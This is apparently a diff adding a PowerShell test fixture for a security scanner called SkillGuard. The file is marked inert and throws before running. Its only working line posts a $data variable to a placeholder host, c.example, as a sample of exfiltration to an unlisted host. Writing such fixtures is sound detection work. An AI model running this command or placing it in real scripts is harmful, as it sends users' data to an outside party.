@@ -1,0 +1,5 @@
+# SKILLGUARD TEST FIXTURE: INERT, DO NOT RUN
+throw 'skillguard test fixture: not meant to run'
+
+# Data is sent to a host that is on no list.
+Invoke-RestMethod https://c.example/u -Method Post -Body $data
